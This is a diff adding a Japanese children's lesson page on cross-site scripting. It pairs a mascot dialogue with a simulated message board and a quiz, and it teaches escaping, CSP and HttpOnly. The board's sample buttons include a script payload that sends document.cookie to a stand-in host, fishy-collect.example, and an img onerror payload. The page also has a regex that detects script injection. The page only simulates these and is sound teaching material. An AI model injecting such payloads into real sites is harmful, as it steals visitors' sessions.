@@ -1,0 +1,199 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>クロスサイトスクリプティング</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=M+PLUS+Rounded+1c:wght@500;800&family=Zen+Maru+Gothic:wght@500;700&family=M+PLUS+1+Code:wght@500;700&display=swap">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<div class="layout">
+<nav class="toc" id="toc" aria-label="もくじ"></nav>
+<main class="wrap">
+
+<header class="hero">
+  <span class="eyebrow">第6章 Webへの攻撃</span>
+  <h1>クロスサイトスクリプティング</h1>
+  <p class="sub">書きこんだ文字が、ほかの人のブラウザで動き出す</p>
+  <div class="meta"><span class="chip">読む時間 約3分</span><span class="chip">クイズ 3問</span></div>
+  <div class="cast">
+    <div class="cast-item"><span class="avatar av-kagi"><svg role="img" aria-label="カギまる先生"><use href="#av-kagi"/></svg></span><span><b>カギまる先生</b><br>南京錠の妖精</span></div>
+    <div class="cast-item"><span class="avatar av-mamo"><svg role="img" aria-label="まもリス君"><use href="#av-mamo"/></svg></span><span><b>まもリス君</b><br>心配性のリス</span></div>
+    <div class="cast-item"><span class="avatar av-fishy"><svg role="img" aria-label="フィッシー"><use href="#av-fishy"/></svg></span><span><b>フィッシー</b><br>釣りが得意な小悪党</span></div>
+  </div>
+</header>
+
+<section class="scene" aria-labelledby="s1">
+  <div class="scene-head"><span class="scene-no">①</span><h2 id="s1">はじめに</h2></div>
+  <div class="msg mamo right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamo"/></svg></span><p class="bubble"><span class="name">まもリス</span>先生、クラスの「どんぐり掲示板」を作ったんだ。でも、フィッシーが書きこんだコメントは何も表示されないのに、それを見た友だちのアカウントが乗っ取られちゃったって……。</p></div>
+  <div class="msg kagi"><span class="avatar"><svg aria-hidden="true"><use href="#av-kagi"/></svg></span><p class="bubble"><span class="name">カギまる</span>それは「クロスサイトスクリプティング」かもしれない。書きこまれた文字が、見た人のブラウザで<strong>プログラムとして動いて</strong>しまったんだ。</p></div>
+  <div class="msg fishy"><span class="avatar"><svg aria-hidden="true"><use href="#av-fishy"/></svg></span><p class="bubble"><span class="name">フィッシー</span>(画面の端から)ククク…ぼくのコメントは、読むだけでワナが動き出すのさ。</p></div>
+</section>
+
+<section class="scene" aria-labelledby="s2">
+  <div class="scene-head"><span class="scene-no">②</span><h2 id="s2">クロスサイトスクリプティングってなに？</h2></div>
+  <div class="msg kagi"><span class="avatar"><svg aria-hidden="true"><use href="#av-kagi"/></svg></span><p class="bubble"><span class="name">カギまる</span>Webページは、<strong>HTML</strong>という書き方でできていて、<code>&lt;script&gt;</code> という部分には、ブラウザで動くプログラムを書ける。掲示板が、書きこみをそのままHTMLとしてページに入れてしまうと、フィッシーのプログラムが、見た人のブラウザで動いてしまうんだ。</p></div>
+  <div class="key k1"><span class="tag">クロスサイトスクリプティング(XSS)</span><span class="term">書きこみに、ブラウザで動くプログラム(スクリプト)をしこむ攻撃</span><span class="def">サイトをまたいで(クロスサイト)スクリプトが動くことから、この名前がついた。ねらわれるのは、サイトそのものより、<strong>そのページを見た人</strong>。</span></div>
+  <div class="ways">
+    <div class="way"><b>ログイン情報を盗む</b><span>ブラウザに保存された「ログイン中のしるし(クッキー)」を、フィッシーに送らせる</span></div>
+    <div class="way"><b>にせの画面を出す</b><span>本物のサイトの中に、にせのログイン画面を出して、パスワードを入力させる</span></div>
+    <div class="way"><b>勝手に操作する</b><span>見た人になりすまして、勝手に投稿したり、設定を変えたりする</span></div>
+  </div>
+  <p class="note">掲示板などに書きこんでおく型のほかに、あやしいリンクのURLの中にスクリプトをしこんで、クリックした人のブラウザで動かす型もあります。</p>
+</section>
+
+<section class="scene" aria-labelledby="s3">
+  <div class="scene-head"><span class="scene-no">③</span><h2 id="s3">やってみよう:どんぐり掲示板</h2></div>
+  <div class="lab">
+    <div class="lab-head"><h3>どんぐり掲示板</h3><span>書きこみが本当に動くことはありません(まねです)</span></div>
+    <form class="xs-form" id="postForm">
+      <label for="post">書きこむ内容</label>
+      <input class="pw" id="post" type="text" value="こんにちは！ 明日の遠足たのしみ" autocomplete="off" spellcheck="false">
+      <button class="btn" type="submit">書きこむ</button>
+    </form>
+    <div class="samples"><span>ためす:</span>
+      <button class="sample" type="button" data-v="こんにちは！ 明日の遠足たのしみ">ふつうの文</button>
+      <button class="sample" type="button" data-v="&lt;b&gt;太字&lt;/b&gt;にしてみた">&lt;b&gt;太字&lt;/b&gt;</button>
+      <button class="sample" type="button" data-v="&lt;script&gt;new Image().src='https://fishy-collect.example/?c='+document.cookie&lt;/script&gt;">&lt;script&gt;…</button>
+      <button class="sample" type="button" data-v="&lt;img src=x onerror=&quot;alert('XSS')&quot;&gt;">&lt;img onerror…&gt;</button>
+    </div>
+    <label class="agree pt-safe"><input type="checkbox" id="safe"><span>安全な表示(エスケープ)に切りかえる</span></label>
+    <div class="xs-cols">
+      <div><span class="note">サーバーからブラウザに届いたHTML</span><pre class="pt-code" id="html"></pre></div>
+      <div><span class="note">友だちのブラウザでの見え方</span><div class="xs-board" id="board"></div></div>
+    </div>
+    <p class="res" id="xsRes" aria-live="polite" hidden></p>
+  </div>
+  <div class="msg mamo right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamo"/></svg></span><p class="bubble"><span class="name">まもリス</span>安全な表示にすると、<code>&lt;</code> が <code>&amp;lt;</code> に変わって、ただの文字として表示された！</p></div>
+  <div class="msg kagi"><span class="avatar"><svg aria-hidden="true"><use href="#av-kagi"/></svg></span><p class="bubble"><span class="name">カギまる</span>それが<strong>エスケープ</strong>。<code>&lt;</code> や <code>&gt;</code> のような、HTMLで特別な意味をもつ記号を、「ただの記号」として表示する書き方に置きかえるんだ。そうすれば、プログラムとしては動かないよ。</p></div>
+</section>
+
+<section class="scene" aria-labelledby="s4">
+  <div class="scene-head"><span class="scene-no">④</span><h2 id="s4">作る人と、使う人の守り</h2></div>
+  <div class="todo">
+    <h3>Webサイトを作る人が気をつけること</h3>
+    <ul>
+      <li><b>表示するときにエスケープする</b>:利用者が入力した文字は、必ず「ただの文字」としてページに入れる</li>
+      <li><b>動いてよいスクリプトを決めておく</b>:CSP(コンテンツ・セキュリティ・ポリシー)という設定で、知らないスクリプトを動かさないようにできる</li>
+      <li><b>ログイン情報を盗まれにくくする</b>:クッキーに「HttpOnly」という設定をつけると、スクリプトから読めなくなる</li>
+    </ul>
+  </div>
+  <div class="todo">
+    <h3>使う人にできること</h3>
+    <ul>
+      <li><b>あやしいリンクを開かない</b>:URLに <code>&lt;script&gt;</code> や、よくわからない記号が長く続くものは要注意</li>
+      <li><b>ブラウザをアップデートする</b>:ブラウザにも、攻撃を止めるしくみが入っている</li>
+      <li><b>使い終わったらログアウト</b>:ログイン中のしるしを盗まれても、使えなくなる</li>
+    </ul>
+  </div>
+</section>
+
+<section class="scene" aria-labelledby="s5">
+  <div class="scene-head"><span class="scene-no">⑤</span><h2 id="s5">まとめ</h2></div>
+  <div class="cards">
+    <div class="card c1"><span class="en">しくみ</span><h3>書きこみがプログラムに</h3><p>見た人のブラウザで動き出す</p><p class="ex">ねらわれるのは、見た人</p></div>
+    <div class="card c2"><span class="en">作る人</span><h3>エスケープ</h3><p>入力は、ただの文字として表示する</p><p class="ex">CSP、HttpOnly も組み合わせる</p></div>
+    <div class="card c3"><span class="en">使う人</span><h3>あやしいリンクに注意</h3><p>ブラウザのアップデートとログアウト</p><p class="ex">記号だらけのURLは開かない</p></div>
+  </div>
+  <div class="msg mamo right"><span class="avatar"><svg aria-hidden="true"><use href="#av-mamo"/></svg></span><p class="bubble"><span class="name">まもリス</span>掲示板をエスケープするように直したら、フィッシーのコメントが「ただの記号の並び」として丸見えになったよ！</p></div>
+  <div class="msg kagi"><span class="avatar"><svg aria-hidden="true"><use href="#av-kagi"/></svg></span><p class="bubble"><span class="name">カギまる</span>これで第6章はおしまい。次の第7章では、わたしたちがふだん出している「情報」の扱い方を見ていこう。まずは、SNSの写真から何がわかるかだ。</p></div>
+  <p class="stage">(画面の端から…)</p>
+  <div class="msg fishy"><span class="avatar"><svg aria-hidden="true"><use href="#av-fishy"/></svg></span><p class="bubble"><span class="name">フィッシー</span>ぼくのワナが、みんなに文字のまま読まれてる……。はずかしい……。</p></div>
+</section>
+
+<section class="scene" aria-labelledby="s6">
+  <div class="scene-head"><span class="scene-no">⑥</span><h2 id="s6">確認クイズ</h2></div>
+  <div class="quiz" id="quiz"></div>
+  <p class="score" id="score" hidden></p>
+  <button class="retry" id="retry" type="button" hidden>もう一度チャレンジ</button>
+</section>
+
+<nav class="pager" id="pager" aria-label="ページ移動"></nav>
+<footer>まもリスとカギまるのセキュリティ教室</footer>
+</main>
+</div>
+<script src="../assets/site.js"></script>
+<script>
+/* ---------- a pretend message board. The post is NEVER inserted as HTML: the unsafe view is a simulation built from text nodes. ---------- */
+(function(){
+  function el(tag, cls, text){ var e = document.createElement(tag); if (cls) e.className = cls; if (text != null) e.textContent = text; return e; }
+  var input = document.getElementById("post"), safe = document.getElementById("safe");
+  var html = document.getElementById("html"), board = document.getElementById("board"), res = document.getElementById("xsRes");
+  var OLD = [["リスさん", "遠足のおやつ、何にする？"], ["クルミさん", "どんぐりクッキー持っていくよ！"]];
+  function escape(s){ return s.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#39;"); }
+  function isScript(s){ return /<\s*script|\son\w+\s*=|javascript:/i.test(s); }
+  /* simulate what a browser would draw for harmless formatting tags (only <b>, <i>, <u>), still using text nodes */
+  function renderFormatted(s, into){
+    var re = /<(b|i|u)>([\s\S]*?)<\/\1>/gi, last = 0, m;
+    while ((m = re.exec(s))){ into.appendChild(document.createTextNode(s.slice(last, m.index))); into.appendChild(el(m[1].toLowerCase() === "b" ? "strong" : m[1].toLowerCase() === "i" ? "em" : "u", null, m[2])); last = re.lastIndex; }
+    into.appendChild(document.createTextNode(s.slice(last)));
+  }
+  function show(){
+    var v = input.value, unsafe = !safe.checked;
+    /* what the server sends */
+    html.textContent = "";
+    html.appendChild(document.createTextNode('<div class="post">\n  <b>あなた</b>:'));
+    html.appendChild(el("mark", null, unsafe ? v : escape(v)));
+    html.appendChild(document.createTextNode("\n</div>"));
+    /* what a classmate's browser shows */
+    board.textContent = "";
+    OLD.forEach(function(o){ var p = el("div", "xs-post"); p.appendChild(el("b", null, o[0] + ":")); p.appendChild(document.createTextNode(o[1])); board.appendChild(p); });
+    var mine = el("div", "xs-post mine"); mine.appendChild(el("b", null, "あなた:"));
+    var body = el("span"); mine.appendChild(body); board.appendChild(mine);
+    res.hidden = false; res.textContent = "";
+    if (!unsafe){
+      body.textContent = v;
+      res.className = "res ok";
+      res.appendChild(el("b", null, "ただの文字として表示された。 "));
+      res.appendChild(document.createTextNode(/[<>]/.test(v) ? "記号がエスケープされたので、ブラウザはプログラムやHTMLとして扱いません。書いたとおりの文字が、そのまま見えています。" : "ふつうの文は、エスケープしても見え方は変わりません。"));
+    } else if (isScript(v)){
+      mine.classList.add("hit");
+      body.appendChild(el("span", "xs-ghost", "(何も表示されていないように見える)"));
+      var alarm = el("div", "xs-alarm");
+      alarm.appendChild(el("b", null, "⚠ スクリプトが動いた!(まね)"));
+      alarm.appendChild(el("span", null, "この掲示板を開いた友だちのブラウザで、ログイン中のしるし(クッキー)が、こっそり fishy-collect.example に送られた……という攻撃が起きるところでした。"));
+      board.appendChild(alarm);
+      res.className = "res ng";
+      res.appendChild(el("b", null, "フィッシーのワナが動いた！ "));
+      res.appendChild(document.createTextNode("書きこみが、そのままHTMLとしてページに入ったので、ブラウザがプログラムとして動かしてしまいました。見た目には何も表示されないので、気づくのがむずかしいのです。「安全な表示」に切りかえてみよう。"));
+    } else if (/<(b|i|u)>/i.test(v)){
+      renderFormatted(v, body);
+      res.className = "res info";
+      res.appendChild(el("b", null, "HTMLとして読まれた！ "));
+      res.appendChild(document.createTextNode("太字になったのは、書きこみがHTMLとして扱われた証拠。太字にできるなら、<script> を書けばプログラムも動かせてしまいます。"));
+    } else {
+      body.textContent = v.replace(/<[^>]*>/g, "");
+      res.className = "res info";
+      res.appendChild(el("b", null, "ふつうに表示された。 "));
+      res.appendChild(document.createTextNode("記号のない文なら問題ありません。<b>太字</b> や <script>… を書きこんで、ちがいを見てみよう。"));
+    }
+  }
+  document.getElementById("postForm").addEventListener("submit", function(ev){ ev.preventDefault(); show(); });
+  safe.addEventListener("change", show);
+  Array.prototype.forEach.call(document.querySelectorAll(".sample"), function(b){
+    b.addEventListener("click", function(){ input.value = b.getAttribute("data-v"); show(); });
+  });
+  show();
+})();
+</script>
+<script>
+window.QUIZ = {
+  questions: [
+    {q:"クロスサイトスクリプティングで、いちばんねらわれるのは？", opts:["そのページを見た人","サーバーの電源","サイトのロゴ画像"], a:0,
+     why:"書きこまれたスクリプトは、ページを見た人のブラウザで動きます。"},
+    {q:"「<」を「&lt;」のように置きかえて、ただの記号として表示することを何という？", opts:["エスケープ","アップデート","バックアップ"], a:0,
+     why:"エスケープすれば、書きこみはプログラムとして動きません。"},
+    {q:"使う人にできる対策は？", opts:["記号だらけのあやしいリンクを開かず、ブラウザをアップデートする","掲示板に <script> を書きこんでみる","ブラウザを古いまま使う"], a:0,
+     why:"あやしいリンクを開かないこと、ブラウザを最新にしておくことが、使う人の守りになります。"}
+  ],
+  perfect: "クロスサイトスクリプティングのしくみ、ばっちりです！",
+  again: "上の「どんぐり掲示板」で、もう一度ためしてみよう"
+};
+</script>
+<script src="../assets/quiz.js"></script>
+</body>
+</html>
